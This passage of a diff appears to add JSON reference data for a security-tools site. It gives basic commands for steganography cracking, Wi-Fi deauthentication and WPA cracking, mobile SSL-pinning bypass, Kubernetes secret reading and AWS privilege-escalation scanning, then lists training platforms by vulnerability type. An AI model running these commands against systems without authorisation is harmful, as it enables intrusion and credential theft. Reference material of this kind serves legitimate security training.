+      "summary": "Steganography tooling: steghide embeds/extracts data in JPEG/BMP/WAV, stegseek cracks steghide passphrases at huge speed, and zsteg finds LSB-hidden data in PNG/BMP.",
+      "install": "Arch: `yay -S steghide stegseek zsteg` (AUR). Kali/Debian: `sudo apt install steghide` and install stegseek from its release; `gem install zsteg`.",
+      "basics": [
+        {
+          "title": "Extract (known passphrase)",
+          "command": "steghide extract -sf image.jpg"
+        },
+        {
+          "title": "Embed data",
+          "command": "steghide embed -cf cover.jpg -ef secret.txt"
+        },
+        {
+          "title": "Crack steghide passphrase",
+          "command": "stegseek image.jpg rockyou.txt"
+        },
+        {
+          "title": "Scan a PNG for LSB data",
+          "command": "zsteg image.png"
+        },
+        {
+          "title": "zsteg all checks",
+          "command": "zsteg -a image.png"
+        }
+      ],
+      "interfacing": "stegseek is the fast way to brute a steghide passphrase (and can carve without one via --seed). zsteg targets PNG/BMP LSB tricks steghide doesn't. Run exiftool/binwalk first to confirm the file type and look for appended data before stego-specific tools.",
+      "docs": [
+        {
+          "name": "stegseek README",
+          "url": "https://github.com/RickdeJager/stegseek"
+        },
+        {
+          "name": "zsteg README",
+          "url": "https://github.com/zed-0xff/zsteg"
+        }
+      ]
+    },
+    {
+      "id": "aircrack-ng",
+      "name": "Aircrack-ng",
+      "url": "https://www.aircrack-ng.org",
+      "icon": "lucide:wifi",
+      "category": "wireless",
+      "summary": "The standard Wi-Fi security suite: monitor-mode capture, deauthentication, handshake capture and WEP/WPA-PSK cracking.",
+      "install": "Arch: `sudo pacman -S aircrack-ng`. Kali/Debian: `sudo apt install aircrack-ng`.",
+      "basics": [
+        {
+          "title": "Enable monitor mode",
+          "command": "sudo airmon-ng start wlan0"
+        },
+        {
+          "title": "Scan for networks",
+          "command": "sudo airodump-ng wlan0mon"
+        },
+        {
+          "title": "Capture a target's handshake",
+          "command": "sudo airodump-ng -c <ch> --bssid <AP> -w cap wlan0mon"
+        },
+        {
+          "title": "Deauth to force a handshake",
+          "command": "sudo aireplay-ng --deauth 5 -a <AP> -c <client> wlan0mon"
+        },
+        {
+          "title": "Crack the WPA handshake",
+          "command": "aircrack-ng -w rockyou.txt cap-01.cap"
+        }
+      ],
+      "interfacing": "Requires a card that supports monitor mode and injection. Capture the 4-way handshake (airodump shows 'WPA handshake' when caught), then crack offline with aircrack-ng or convert to hashcat mode 22000 for GPU speed. Only test networks you are authorised to.",
+      "docs": [
+        {
+          "name": "Aircrack-ng docs",
+          "url": "https://www.aircrack-ng.org/documentation.html"
+        }
+      ]
+    },
+    {
+      "id": "frida",
+      "name": "Frida / Objection",
+      "url": "https://frida.re",
+      "icon": "lucide:smartphone",
+      "category": "mobile",
+      "summary": "A dynamic instrumentation toolkit to hook and modify running apps (Android/iOS/desktop) at runtime; Objection builds on it for point-and-shoot mobile runtime assessment (SSL pinning bypass, class exploration).",
+      "install": "`pipx install frida-tools objection`. Push the matching frida-server to a rooted Android device/emulator; Arch also packages `frida`/`frida-tools`.",
+      "basics": [
+        {
+          "title": "List processes on device",
+          "command": "frida-ps -U"
+        },
+        {
+          "title": "Hook with a script",
+          "command": "frida -U -n <app> -l hook.js"
+        },
+        {
+          "title": "Trace methods",
+          "command": "frida-trace -U -n <app> -i 'open*'"
+        },
+        {
+          "title": "Objection: explore an app",
+          "command": "objection -g <package> explore"
+        },
+        {
+          "title": "Objection: bypass SSL pinning",
+          "command": "android sslpinning disable"
+        }
+      ],
+      "interfacing": "frida-server version must match the client. -U targets USB devices. Objection's REPL wraps common Frida hooks (SSL pinning, root detection, class/method enumeration). Combine with a proxy (Burp) once pinning is bypassed to inspect app traffic.",
+      "docs": [
+        {
+          "name": "Frida docs",
+          "url": "https://frida.re/docs/home/"
+        },
+        {
+          "name": "Objection wiki",
+          "url": "https://github.com/sensepost/objection/wiki"
+        }
+      ]
+    },
+    {
+      "id": "jadx-apktool",
+      "name": "jadx / apktool",
+      "url": "https://github.com/skylot/jadx",
+      "icon": "si:android",
+      "category": "mobile",
+      "summary": "Android static-analysis staples: jadx decompiles APK/DEX to readable Java, apktool disassembles resources and smali and rebuilds/re-signs modified APKs.",
+      "install": "Arch: `sudo pacman -S jadx` and `yay -S android-apktool` (AUR). Kali/Debian: `sudo apt install jadx apktool`.",
+      "basics": [
+        {
+          "title": "Decompile to Java (GUI)",
+          "command": "jadx-gui app.apk"
+        },
+        {
+          "title": "Decompile to a directory (CLI)",
+          "command": "jadx -d out/ app.apk"
+        },
+        {
+          "title": "Decode an APK (smali + resources)",
+          "command": "apktool d app.apk -o app_src"
+        },
+        {
+          "title": "Rebuild after edits",
+          "command": "apktool b app_src -o patched.apk"
+        },
+        {
+          "title": "Re-sign the rebuilt APK",
+          "command": "apksigner sign --ks my.keystore patched.apk"
+        }
+      ],
+      "interfacing": "jadx is best for reading logic and finding secrets/endpoints; apktool for editing smali/resources then rebuilding. After apktool b you must zipalign/apksign before install. Pull the APK with `adb shell pm path <pkg>` then `adb pull`. Pair with Frida for the dynamic side.",
+      "docs": [
+        {
+          "name": "jadx README",
+          "url": "https://github.com/skylot/jadx"
+        },
+        {
+          "name": "apktool docs",
+          "url": "https://apktool.org/docs/"
+        }
+      ]
+    },
+    {
+      "id": "mobsf",
+      "name": "MobSF",
+      "url": "https://github.com/MobSF/Mobile-Security-Framework-MobSF",
+      "icon": "lucide:smartphone",
+      "category": "mobile",
+      "summary": "Mobile Security Framework: an automated static+dynamic analysis platform for Android/iOS apps that produces a security report (permissions, secrets, insecure APIs, trackers) from an uploaded APK/IPA.",
+      "install": "Easiest via Docker: `docker run -it --rm -p 8000:8000 opensecurity/mobile-security-framework-mobsf:latest`, then browse to http://localhost:8000.",
+      "basics": [
+        {
+          "title": "Run via Docker",
+          "command": "docker run -it --rm -p 8000:8000 opensecurity/mobile-security-framework-mobsf:latest"
+        },
+        {
+          "title": "Analyse an app",
+          "command": "# upload the APK/IPA in the web UI; static analysis runs automatically"
+        },
+        {
+          "title": "Dynamic analysis",
+          "command": "# connect an Android VM/emulator for the dynamic analyzer"
+        },
+        {
+          "title": "Automate via REST API",
+          "command": "curl -F 'file=@app.apk' http://localhost:8000/api/v1/upload -H 'Authorization: <API_KEY>'"
+        }
+      ],
+      "interfacing": "Static analysis needs only the uploaded binary; dynamic analysis needs a connected Android instance. The REST API (upload/scan/report) supports CI pipelines. Use its findings as a triage map, then dig in manually with jadx/Frida.",
+      "docs": [
+        {
+          "name": "MobSF docs",
+          "url": "https://mobsf.github.io/docs/"
+        }
+      ]
+    },
+    {
+      "id": "trivy",
+      "name": "Trivy",
+      "url": "https://github.com/aquasecurity/trivy",
+      "icon": "si:trivy",
+      "category": "devsecops",
+      "summary": "A fast, all-in-one scanner for container images, filesystems, git repos and IaC - finding vulnerable packages, misconfigurations and leaked secrets.",
+      "install": "Arch: `sudo pacman -S trivy`. Or the install script from Aqua Security.",
+      "basics": [
+        {
+          "title": "Scan a container image",
+          "command": "trivy image nginx:latest"
+        },
+        {
+          "title": "Scan a filesystem",
+          "command": "trivy fs ."
+        },
+        {
+          "title": "Scan IaC/config",
+          "command": "trivy config ./terraform"
+        },
+        {
+          "title": "Fail CI on severity",
+          "command": "trivy image --exit-code 1 --severity CRITICAL,HIGH <image>"
+        },
+        {
+          "title": "Scan a repo",
+          "command": "trivy repo https://github.com/org/repo"
+        }
+      ],
+      "interfacing": "--format json/sarif/cyclonedx feeds CI dashboards and SBOM tooling; --exit-code gates pipelines. Covers vuln, misconfig, secret and license scanning in one binary. Pair with semgrep (code) and gitleaks (history) for layered DevSecOps.",
+      "docs": [
+        {
+          "name": "Trivy docs",
+          "url": "https://trivy.dev/latest/docs/"
+        }
+      ]
+    },
+    {
+      "id": "semgrep",
+      "name": "Semgrep",
+      "url": "https://semgrep.dev",
+      "icon": "lucide:code",
+      "category": "devsecops",
+      "summary": "A fast, multi-language static analysis (SAST) tool that matches code patterns with readable YAML rules - good for finding vulnerability patterns and enforcing secure-coding rules.",
+      "install": "`pipx install semgrep`. Arch: `yay -S semgrep-bin` (AUR). Also runs via Docker.",
+      "basics": [
+        {
+          "title": "Scan with the default rulesets",
+          "command": "semgrep scan --config auto ."
+        },
+        {
+          "title": "Use a specific ruleset",
+          "command": "semgrep scan --config p/owasp-top-ten ."
+        },
+        {
+          "title": "Run a custom rule",
+          "command": "semgrep scan --config my-rules.yml ."
+        },
+        {
+          "title": "SARIF output for CI",
+          "command": "semgrep scan --config auto --sarif -o out.sarif ."
+        },
+        {
+          "title": "Fail on findings",
+          "command": "semgrep ci"
+        }
+      ],
+      "interfacing": "Rules are pattern-based YAML (semgrep.dev/registry has thousands); write your own to codify project-specific bugs. SARIF/JSON output integrates with GitHub code scanning. `semgrep ci` is tuned for pipeline use with diff-aware scanning.",
+      "docs": [
+        {
+          "name": "Semgrep docs",
+          "url": "https://semgrep.dev/docs/"
+        }
+      ]
+    },
+    {
+      "id": "secrets-scanners",
+      "name": "gitleaks / TruffleHog",
+      "url": "https://github.com/gitleaks/gitleaks",
+      "icon": "lucide:key",
+      "category": "devsecops",
+      "summary": "Secret scanners that detect hardcoded credentials and API keys in code and git history; TruffleHog additionally verifies whether found secrets are live.",
+      "install": "gitleaks - Arch: `sudo pacman -S gitleaks`. TruffleHog - `yay -S trufflehog` (AUR) or the official install script.",
+      "basics": [
+        {
+          "title": "gitleaks scan a repo (incl. history)",
+          "command": "gitleaks detect --source . -v"
+        },
+        {
+          "title": "gitleaks scan working dir only",
+          "command": "gitleaks detect --no-git"
+        },
+        {
+          "title": "TruffleHog scan git with verification",
+          "command": "trufflehog git file://. --only-verified"
+        },
+        {
+          "title": "TruffleHog scan GitHub org",
+          "command": "trufflehog github --org=<org> --only-verified"
+        },
+        {
+          "title": "TruffleHog scan an S3 bucket",
+          "command": "trufflehog s3 --bucket=<name>"
+        }
+      ],
+      "interfacing": "gitleaks is great as a pre-commit/CI gate (it reports entropy and rule matches across history). TruffleHog's --only-verified actively tests credentials against the provider, cutting false positives. Run both: gitleaks for breadth, TruffleHog to confirm live secrets.",
+      "docs": [
+        {
+          "name": "gitleaks README",
+          "url": "https://github.com/gitleaks/gitleaks"
+        },
+        {
+          "name": "TruffleHog docs",
+          "url": "https://github.com/trufflesecurity/trufflehog"
+        }
+      ]
+    },
+    {
+      "id": "kube-security",
+      "name": "kubectl / kube-hunter",
+      "url": "https://kubernetes.io/docs/reference/kubectl/",
+      "icon": "si:kubernetes",
+      "category": "cloud",
+      "summary": "kubectl is the Kubernetes API client used to enumerate and manipulate a cluster; kube-hunter probes a cluster for exploitable weaknesses from an attacker's viewpoint.",
+      "install": "kubectl - Arch: `sudo pacman -S kubectl`. kube-hunter - `pipx install kube-hunter` (project archived but still usable).",
+      "basics": [
+        {
+          "title": "Check your permissions",
+          "command": "kubectl auth can-i --list"
+        },
+        {
+          "title": "Enumerate resources",
+          "command": "kubectl get pods,secrets,serviceaccounts -A"
+        },
+        {
+          "title": "Read a secret",
+          "command": "kubectl get secret <name> -o jsonpath='{.data}'"
+        },
+        {
+          "title": "Exec into a pod",
+          "command": "kubectl exec -it <pod> -- /bin/sh"
+        },
+        {
+          "title": "Hunt a cluster remotely",
+          "command": "kube-hunter --remote <api-server>"
+        }
+      ],
+      "interfacing": "A found service-account token (/var/run/secrets/...) used with kubectl reveals in-cluster access; `auth can-i --list` maps privilege. kube-hunter enumerates exposed components/ports and known weaknesses. For deeper RBAC/privesc path analysis, combine with BloodHound-style graphing tools for k8s. Respect scope - only test clusters you own.",
+      "docs": [
+        {
+          "name": "kubectl reference",
+          "url": "https://kubernetes.io/docs/reference/kubectl/"
+        },
+        {
+          "name": "kube-hunter",
+          "url": "https://github.com/aquasecurity/kube-hunter"
+        }
+      ]
+    },
+    {
+      "id": "pacu",
+      "name": "Pacu",
+      "url": "https://github.com/RhinoSecurityLabs/pacu",
+      "icon": "lucide:cloud",
+      "category": "cloud",
+      "summary": "An AWS exploitation framework (Metasploit-style) for offensive cloud testing: enumerate services, find privilege-escalation paths, and abuse misconfigurations across an AWS account.",
+      "install": "`pipx install pacu`. Requires configured AWS credentials (e.g. via the AWS CLI) for the target account.",
+      "basics": [
+        {
+          "title": "Start Pacu",
+          "command": "pacu"
+        },
+        {
+          "title": "Import AWS keys",
+          "command": "import_keys --all   # or set_keys"
+        },
+        {
+          "title": "List/search modules",
+          "command": "ls   # and: search privesc"
+        },
+        {
+          "title": "Enumerate account/permissions",
+          "command": "run iam__enum_permissions"
+        },
+        {
+          "title": "Find privesc paths",
+          "command": "run iam__privesc_scan"
+        }
+      ],
+      "interfacing": "Works from AWS credentials you already hold (keys, assumed roles). Modules are namespaced by service (iam__, ec2__, s3__); results persist in a session database for chaining. Pair with ScoutSuite/Prowler for posture assessment and Pacu for active exploitation. Only test accounts you are authorised for.",
+      "docs": [
+        {
+          "name": "Pacu wiki",
+          "url": "https://github.com/RhinoSecurityLabs/pacu/wiki"
+        }
+      ]
+    },
+    {
+      "id": "cloud-audit",
+      "name": "ScoutSuite / Prowler",
+      "url": "https://github.com/nccgroup/ScoutSuite",
+      "icon": "lucide:cloud",
+      "category": "cloud",
+      "summary": "Multi-cloud security-posture auditors: ScoutSuite produces an HTML report of misconfigurations across AWS/Azure/GCP; Prowler runs hundreds of checks mapped to CIS/compliance benchmarks.",
+      "install": "`pipx install scoutsuite` and `pipx install prowler`. Both use your cloud provider credentials (AWS CLI, az, gcloud).",
+      "basics": [
+        {
+          "title": "ScoutSuite AWS audit",
+          "command": "scout aws"
+        },
+        {
+          "title": "ScoutSuite Azure/GCP",
+          "command": "scout azure --cli   # or: scout gcp --user-account"
+        },
+        {
+          "title": "Prowler AWS assessment",
+          "command": "prowler aws"
+        },
+        {
+          "title": "Prowler specific checks/compliance",
+          "command": "prowler aws --compliance cis_2.0_aws"
+        },
+        {
+          "title": "Prowler for Azure",
+          "command": "prowler azure --az-cli-auth"
+        }
+      ],
+      "interfacing": "Both read provider credentials and need read/security-audit roles. ScoutSuite outputs a browsable HTML report; Prowler emits JSON/CSV/HTML and maps findings to CIS and other frameworks for compliance. Use these for defensive posture review, then Pacu for active exploitation of the gaps they reveal.",
+      "docs": [
+        {
+          "name": "ScoutSuite wiki",
+          "url": "https://github.com/nccgroup/ScoutSuite/wiki"
+        },
+        {
+          "name": "Prowler docs",
+          "url": "https://docs.prowler.com/"
+        }
+      ]
+    }
+  ],
+  "practice_by_category": {
+    "sqli": [
+      {
+        "name": "PortSwigger: SQL injection",
+        "url": "https://portswigger.net/web-security/sql-injection",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "Root-Me Web-Server (SQLi) challenges",
+        "url": "https://www.root-me.org/en/Challenges/Web-Server/",
+        "platform": "root-me"
+      },
+      {
+        "name": "OWASP Juice Shop (injection challenges)",
+        "url": "https://owasp.org/www-project-juice-shop/",
+        "platform": "juice-shop"
+      },
+      {
+        "name": "DVWA SQL Injection module",
+        "url": "https://github.com/digininja/DVWA",
+        "platform": "dvwa"
+      }
+    ],
+    "xss": [
+      {
+        "name": "PortSwigger: Cross-site scripting",
+        "url": "https://portswigger.net/web-security/cross-site-scripting",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "OWASP Juice Shop (XSS challenges)",
+        "url": "https://owasp.org/www-project-juice-shop/",
+        "platform": "juice-shop"
+      },
+      {
+        "name": "DVWA XSS modules",
+        "url": "https://github.com/digininja/DVWA",
+        "platform": "dvwa"
+      }
+    ],
+    "csrf": [
+      {
+        "name": "PortSwigger: CSRF",
+        "url": "https://portswigger.net/web-security/csrf",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "DVWA CSRF module",
+        "url": "https://github.com/digininja/DVWA",
+        "platform": "dvwa"
+      }
+    ],
+    "ssrf": [
+      {
+        "name": "PortSwigger: SSRF",
+        "url": "https://portswigger.net/web-security/ssrf",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "PayloadsAllTheThings: SSRF",
+        "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Server%20Side%20Request%20Forgery",
+        "platform": "payloadsallthethings"
+      }
+    ],
+    "xxe": [
+      {
+        "name": "PortSwigger: XXE injection",
+        "url": "https://portswigger.net/web-security/xxe",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "PayloadsAllTheThings: XXE",
+        "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/XXE%20Injection",
+        "platform": "payloadsallthethings"
+      }
+    ],
+    "ssti": [
+      {
+        "name": "PortSwigger: SSTI",
+        "url": "https://portswigger.net/web-security/server-side-template-injection",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "PayloadsAllTheThings: SSTI",
+        "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Server%20Side%20Template%20Injection",
+        "platform": "payloadsallthethings"
+      }
+    ],
+    "deserialization": [
+      {
+        "name": "PortSwigger: Insecure deserialization",
+        "url": "https://portswigger.net/web-security/deserialization",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "PentesterLab serialization exercises",
+        "url": "https://pentesterlab.com/exercises",
+        "platform": "pentesterlab"
+      }
+    ],
+    "command-injection": [
+      {
+        "name": "PortSwigger: OS command injection",
+        "url": "https://portswigger.net/web-security/os-command-injection",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "DVWA Command Injection module",
+        "url": "https://github.com/digininja/DVWA",
+        "platform": "dvwa"
+      },
+      {
+        "name": "PayloadsAllTheThings: Command Injection",
+        "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Command%20Injection",
+        "platform": "payloadsallthethings"
+      }
+    ],
+    "path-traversal": [
+      {
+        "name": "PortSwigger: Path traversal",
+        "url": "https://portswigger.net/web-security/file-path-traversal",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "PayloadsAllTheThings: Directory Traversal",
+        "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Directory%20Traversal",
+        "platform": "payloadsallthethings"
+      }
+    ],
+    "file-upload": [
+      {
+        "name": "PortSwigger: File upload vulnerabilities",
+        "url": "https://portswigger.net/web-security/file-upload",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "PayloadsAllTheThings: Upload Insecure Files",
+        "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Upload%20Insecure%20Files",
+        "platform": "payloadsallthethings"
+      }
+    ],
+    "auth-bypass": [
+      {
+        "name": "PortSwigger: Authentication",
+        "url": "https://portswigger.net/web-security/authentication",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "OverTheWire: Natas",
+        "url": "https://overthewire.org/wargames/natas/",
+        "platform": "overthewire"
+      }
+    ],
+    "idor": [
+      {
+        "name": "PortSwigger: Access control & IDOR",
+        "url": "https://portswigger.net/web-security/access-control",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "OWASP Juice Shop (broken access control)",
+        "url": "https://owasp.org/www-project-juice-shop/",
+        "platform": "juice-shop"
+      }
+    ],
+    "open-redirect": [
+      {
+        "name": "PortSwigger: DOM-based open redirection",
+        "url": "https://portswigger.net/web-security/dom-based/open-redirection",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "PayloadsAllTheThings: Open Redirect",
+        "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Open%20Redirect",
+        "platform": "payloadsallthethings"
+      }
+    ],
+    "prototype-pollution": [
+      {
+        "name": "PortSwigger: Prototype pollution",
+        "url": "https://portswigger.net/web-security/prototype-pollution",
+        "platform": "portswigger-academy"
+      }
+    ],
+    "request-smuggling": [
+      {
+        "name": "PortSwigger: HTTP request smuggling",
+        "url": "https://portswigger.net/web-security/request-smuggling",
+        "platform": "portswigger-academy"
+      }
+    ],
+    "web": [
+      {
+        "name": "PortSwigger Web Security Academy (all labs)",
+        "url": "https://portswigger.net/web-security/all-labs",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "OWASP Juice Shop",
+        "url": "https://owasp.org/www-project-juice-shop/",
+        "platform": "juice-shop"
+      },
+      {
+        "name": "Root-Me Web-Client challenges",
+        "url": "https://www.root-me.org/en/Challenges/Web-Client/",
+        "platform": "root-me"
+      },
+      {
+        "name": "OverTheWire: Natas",
+        "url": "https://overthewire.org/wargames/natas/",
+        "platform": "overthewire"
+      }
+    ],
+    "info-disclosure": [
+      {
+        "name": "PortSwigger: Information disclosure",
+        "url": "https://portswigger.net/web-security/information-disclosure",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "CyberDefenders Blue Team labs",
+        "url": "https://cyberdefenders.org/blueteam-ctf-challenges/",
+        "platform": "cyberdefenders"
+      }
+    ],
+    "crypto": [
+      {
+        "name": "CryptoHack challenges",
+        "url": "https://cryptohack.org/challenges/",
+        "platform": "cryptohack"
+      },
+      {
+        "name": "Root-Me Cryptanalysis challenges",
+        "url": "https://www.root-me.org/en/Challenges/Cryptanalysis/",
+        "platform": "root-me"
+      },
+      {
+        "name": "OverTheWire: Krypton",
+        "url": "https://overthewire.org/wargames/krypton/",
+        "platform": "overthewire"
+      },
+      {
+        "name": "picoCTF (Cryptography practice)",
+        "url": "https://play.picoctf.org/practice",
+        "platform": "picoctf"
+      }
+    ],
+    "weak-crypto": [
+      {
+        "name": "CryptoHack (RSA/ECC attack sets)",
+        "url": "https://cryptohack.org/challenges/",
+        "platform": "cryptohack"
+      },
+      {
+        "name": "Root-Me Cryptanalysis",
+        "url": "https://www.root-me.org/en/Challenges/Cryptanalysis/",
+        "platform": "root-me"
+      }
+    ],
+    "pwn": [
+      {
+        "name": "pwn.college dojos",
+        "url": "https://pwn.college/dojos",
+        "platform": "pwn-college"
+      },
+      {
+        "name": "pwnable.tw challenges",
+        "url": "https://pwnable.tw/challenge/",
+        "platform": "pwnable"
+      },
+      {
+        "name": "Exploit Education: Phoenix",
+        "url": "https://exploit.education/phoenix/",
+        "platform": "exploit-education"
+      },
+      {
+        "name": "picoCTF (Binary Exploitation practice)",
+        "url": "https://play.picoctf.org/practice",
+        "platform": "picoctf"
+      }
+    ],
+    "buffer-overflow": [
+      {
+        "name": "Exploit Education: Phoenix",
+        "url": "https://exploit.education/phoenix/",
+        "platform": "exploit-education"
+      },
+      {
+        "name": "OverTheWire: Narnia",
+        "url": "https://overthewire.org/wargames/narnia/",
+        "platform": "overthewire"
+      },
+      {
+        "name": "pwn.college (memory errors)",
+        "url": "https://pwn.college/dojos",
+        "platform": "pwn-college"
+      }
+    ],
+    "use-after-free": [
+      {
+        "name": "pwn.college (heap exploitation)",
+        "url": "https://pwn.college/dojos",
+        "platform": "pwn-college"
+      },
+      {
+        "name": "pwnable.tw challenges",
+        "url": "https://pwnable.tw/challenge/",
+        "platform": "pwnable"
+      }
+    ],
+    "format-string": [
+      {
+        "name": "Exploit Education: Phoenix (format strings)",
+        "url": "https://exploit.education/phoenix/",
+        "platform": "exploit-education"
+      },
+      {
+        "name": "pwn.college",
+        "url": "https://pwn.college/dojos",
+        "platform": "pwn-college"
+      }
+    ],
+    "integer-overflow": [
+      {
+        "name": "Exploit Education: Phoenix",
+        "url": "https://exploit.education/phoenix/",
+        "platform": "exploit-education"
+      },
+      {
+        "name": "pwn.college",
+        "url": "https://pwn.college/dojos",
+        "platform": "pwn-college"
+      }
+    ],
+    "kernel": [
+      {
+        "name": "pwn.college (kernel security)",
+        "url": "https://pwn.college/dojos",
+        "platform": "pwn-college"
+      }
+    ],
+    "sandbox-escape": [
+      {
+        "name": "GTFOBins (restricted shell breakout)",
+        "url": "https://gtfobins.github.io/",
+        "platform": "gtfobins"
+      },
+      {
+        "name": "pwn.college",
+        "url": "https://pwn.college/dojos",
+        "platform": "pwn-college"
+      }
+    ],
+    "reverse": [
+      {
+        "name": "Root-Me Cracking challenges",
+        "url": "https://www.root-me.org/en/Challenges/Cracking/",
+        "platform": "root-me"
+      },
+      {
+        "name": "pwnable.kr",
+        "url": "https://pwnable.kr/play.php",
+        "platform": "pwnable"
+      },
+      {
+        "name": "picoCTF (Reverse Engineering practice)",
+        "url": "https://play.picoctf.org/practice",
+        "platform": "picoctf"
+      },
+      {
+        "name": "Exploit Education: Phoenix",
+        "url": "https://exploit.education/phoenix/",
+        "platform": "exploit-education"
+      }
+    ],
+    "forensics": [
+      {
+        "name": "CyberDefenders Blue Team labs",
+        "url": "https://cyberdefenders.org/blueteam-ctf-challenges/",
+        "platform": "cyberdefenders"
+      },
+      {
+        "name": "Blue Team Labs Online",
+        "url": "https://blueteamlabs.online/home/challenges",
+        "platform": "btlo"
+      },
+      {
+        "name": "Root-Me Forensic challenges",
+        "url": "https://www.root-me.org/en/Challenges/Forensic/",
+        "platform": "root-me"
+      },
+      {
+        "name": "picoCTF (Forensics practice)",
+        "url": "https://play.picoctf.org/practice",
+        "platform": "picoctf"
+      }
+    ],
+    "network": [
+      {
+        "name": "Root-Me Network challenges",
+        "url": "https://www.root-me.org/en/Challenges/Network/",
+        "platform": "root-me"
+      },
+      {
+        "name": "CyberDefenders (PCAP investigations)",
+        "url": "https://cyberdefenders.org/blueteam-ctf-challenges/",
+        "platform": "cyberdefenders"
+      }
+    ],
+    "stego": [
+      {
+        "name": "picoCTF (Forensics/stego practice)",
+        "url": "https://play.picoctf.org/practice",
+        "platform": "picoctf"
+      },
+      {
+        "name": "Root-Me Steganography challenges",
+        "url": "https://www.root-me.org/en/Challenges/Steganography/",
+        "platform": "root-me"
+      }
+    ],
+    "osint": [
+      {
+        "name": "Root-Me OSINT challenges",
+        "url": "https://www.root-me.org/en/Challenges/OSINT/",
+        "platform": "root-me"
+      },
+      {
+        "name": "picoCTF (General Skills / OSINT-style)",
+        "url": "https://play.picoctf.org/practice",
+        "platform": "picoctf"
+      }
+    ],
+    "misc": [
+      {
+        "name": "picoCTF (General Skills practice)",
+        "url": "https://play.picoctf.org/practice",
+        "platform": "picoctf"
+      },
+      {
+        "name": "Root-Me Programming challenges",
+        "url": "https://www.root-me.org/en/Challenges/Programming/",
+        "platform": "root-me"
+      }
+    ],
+    "linux-privesc": [
+      {
+        "name": "OverTheWire: Bandit",
+        "url": "https://overthewire.org/wargames/bandit/",
+        "platform": "overthewire"
+      },
+      {
+        "name": "Exploit Education: Nebula",
+        "url": "https://exploit.education/nebula/",
+        "platform": "exploit-education"
+      },
+      {
+        "name": "GTFOBins",
+        "url": "https://gtfobins.github.io/",
+        "platform": "gtfobins"
+      },
+      {
+        "name": "HackTheBox Starting Point",
+        "url": "https://app.hackthebox.com/starting-point",
+        "platform": "hackthebox"
+      }
+    ],
+    "windows-privesc": [
+      {
+        "name": "LOLBAS",
+        "url": "https://lolbas-project.github.io/",
+        "platform": "lolbas"
+      },
+      {
+        "name": "HackTheBox Academy: Windows Privilege Escalation",
+        "url": "https://academy.hackthebox.com/path/preview/penetration-tester",
+        "platform": "hackthebox-academy"
+      },
+      {
+        "name": "TryHackMe Offensive Pentesting path",
+        "url": "https://tryhackme.com/path/outline/pentesting",
+        "platform": "tryhackme"
+      }
+    ],
+    "privesc": [
+      {
+        "name": "GTFOBins (Linux)",
+        "url": "https://gtfobins.github.io/",
+        "platform": "gtfobins"
+      },
+      {
+        "name": "LOLBAS (Windows)",
+        "url": "https://lolbas-project.github.io/",
+        "platform": "lolbas"
+      },
+      {
+        "name": "VulnHub boot-to-root VMs",
+        "url": "https://www.vulnhub.com/",
+        "platform": "vulnhub"
+      }
+    ],
+    "active-directory": [
+      {
+        "name": "HackTheBox Academy: Penetration Tester path",
+        "url": "https://academy.hackthebox.com/path/preview/penetration-tester",
+        "platform": "hackthebox-academy"
+      },
+      {
+        "name": "TryHackMe Offensive Pentesting path",
+        "url": "https://tryhackme.com/path/outline/pentesting",
+        "platform": "tryhackme"
+      },
+      {
+        "name": "HackTheBox Pro Labs",
+        "url": "https://www.hackthebox.com/hacker/pro-labs",
+        "platform": "hackthebox"
+      },
+      {
+        "name": "OffSec Proving Grounds",
+        "url": "https://www.offsec.com/labs/",
+        "platform": "offsec-proving-grounds"
+      }
+    ],
+    "rce": [
+      {
+        "name": "Vulhub CVE environments",
+        "url": "https://github.com/vulhub/vulhub",
+        "platform": "vulhub"
+      },
+      {
+        "name": "Vulnerability-Lab advisories",
+        "url": "https://www.vulnerability-lab.com/show.php?cat=webapp",
+        "platform": "vulnerability-lab"
+      }
+    ],
+    "cms": [
+      {
+        "name": "Vulhub (CMS CVEs)",
+        "url": "https://github.com/vulhub/vulhub",
+        "platform": "vulhub"
+      },
+      {
+        "name": "VulnHub (CMS boot-to-root VMs)",
+        "url": "https://www.vulnhub.com/",
+        "platform": "vulnhub"
+      }
+    ],
+    "supply-chain": [
+      {
+        "name": "Vulhub (e.g. Log4Shell environment)",
+        "url": "https://github.com/vulhub/vulhub",
+        "platform": "vulhub"
+      },
+      {
+        "name": "Vulnerability-Lab advisories",
+        "url": "https://www.vulnerability-lab.com/",
+        "platform": "vulnerability-lab"
+      }
+    ],
+    "cloud": [
+      {
+        "name": "HackTricks Cloud",
+        "url": "https://cloud.hacktricks.wiki/en/index.html",
+        "platform": "hacktricks"
+      },
+      {
+        "name": "HackTheBox Pro Labs (cloud-themed)",
+        "url": "https://www.hackthebox.com/hacker/pro-labs",
+        "platform": "hackthebox"
+      }
+    ],
+    "containers": [
+      {
+        "name": "Vulhub (container/Docker CVEs)",
+        "url": "https://github.com/vulhub/vulhub",
+        "platform": "vulhub"
+      },
+      {
+        "name": "HackTricks Cloud (Kubernetes/containers)",
+        "url": "https://cloud.hacktricks.wiki/en/index.html",
+        "platform": "hacktricks"
+      }
+    ],
+    "mobile-android": [
+      {
+        "name": "HackTheBox Academy (mobile modules)",
+        "url": "https://academy.hackthebox.com",
+        "platform": "hackthebox-academy"
+      },
+      {
+        "name": "Root-Me Android/App-System challenges",
+        "url": "https://www.root-me.org/en/Challenges/App-System/",
